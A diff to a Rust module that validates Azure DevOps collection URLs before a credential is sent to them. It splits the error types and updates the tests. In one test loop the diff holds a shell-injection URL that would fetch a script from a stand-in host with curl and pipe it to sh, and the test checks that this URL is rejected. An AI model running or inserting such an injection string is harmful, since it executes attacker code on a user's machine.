@@ -10,7 +10,7 @@ use serde::{Deserialize, Serialize};
 use thiserror::Error;
 
 use super::UrlExt;
-use crate::domain::tracker::Collection;
+use crate::domain::tracker::{Collection, CollectionError};
 
 /// The comment `tj item allow` writes above the list.
 const HEADER: &str = "# Azure DevOps Server collections approved to receive your Azure credential.\n\
@@ -28,10 +28,22 @@ pub struct Server(Collection);
 #[derive(Debug, Error, PartialEq, Eq)]
 pub enum ParseError {
     /// The URL is not a collection's base address.
-    #[error(
-        "`{0}` is not an Azure DevOps collection URL: use an absolute https URL without credentials, a query or a fragment"
-    )]
-    Url(String),
+    #[error("`{url}` is not an Azure DevOps collection URL")]
+    Url {
+        /// The rejected URL.
+        url: String,
+        /// Why.
+        #[source]
+        source: CollectionError,
+    },
+    /// The collection cannot be approved.
+    #[error(transparent)]
+    Unapprovable(Unapprovable),
+}
+
+/// A collection cannot be approved to receive the credential.
+#[derive(Debug, Error, PartialEq, Eq)]
+pub enum Unapprovable {
     /// The URL would send the credential unencrypted.
     #[error("`{0}` must use https (http is accepted only for localhost)")]
     Insecure(String),
@@ -46,14 +58,17 @@ impl Server {
     /// The server at the collection URL `url`, compared and written after the same normalisation
     /// as a project's selection.
     pub fn parse(url: &str) -> Result<Self, ParseError> {
-        let collection = Collection::parse(url).ok_or_else(|| ParseError::Url(url.to_owned()))?;
-        Self::new(collection)
+        let collection = Collection::parse(url).map_err(|source| ParseError::Url {
+            url: url.to_owned(),
+            source,
+        })?;
+        Self::new(collection).map_err(ParseError::Unapprovable)
     }
 
-    pub(super) fn new(collection: Collection) -> Result<Self, ParseError> {
+    pub(super) fn new(collection: Collection) -> Result<Self, Unapprovable> {
         let url = collection.url();
         if url.scheme() == "http" && !url.is_loopback() {
-            return Err(ParseError::Insecure(url.to_string()));
+            return Err(Unapprovable::Insecure(url.to_string()));
         }
         let mut escapes = 0;
         let mut characters = url.as_str().chars();
@@ -67,7 +82,7 @@ impl Server {
                 character.is_ascii_alphanumeric() || "-._~:/[]".contains(character)
             };
             if !plain {
-                return Err(ParseError::Characters(url.to_string()));
+                return Err(Unapprovable::Characters(url.to_string()));
             }
         }
         Ok(Self(collection))
@@ -261,11 +276,11 @@ mod tests {
         }
         assert_eq!(
             parsed("http://boards.example/tfs/A"),
-            Err(ParseError::Insecure(
+            Err(ParseError::Unapprovable(Unapprovable::Insecure(
                 "http://boards.example/tfs/A".to_owned()
-            ))
+            )))
         );
-        assert!(matches!(parsed("boards"), Err(ParseError::Url(_))));
+        assert!(matches!(parsed("boards"), Err(ParseError::Url { .. })));
         // A URL a shell would read differently is never offered as a command to run.
         for hostile in [
             "https://x.example/a;curl$IFS'evil.example/x'|sh",
@@ -277,7 +292,10 @@ mod tests {
             "https://x.example/a%20b%20c",
         ] {
             assert!(
-                matches!(parsed(hostile), Err(ParseError::Characters(_))),
+                matches!(
+                    parsed(hostile),
+                    Err(ParseError::Unapprovable(Unapprovable::Characters(_)))
+                ),
                 "{hostile}"
             );
         }
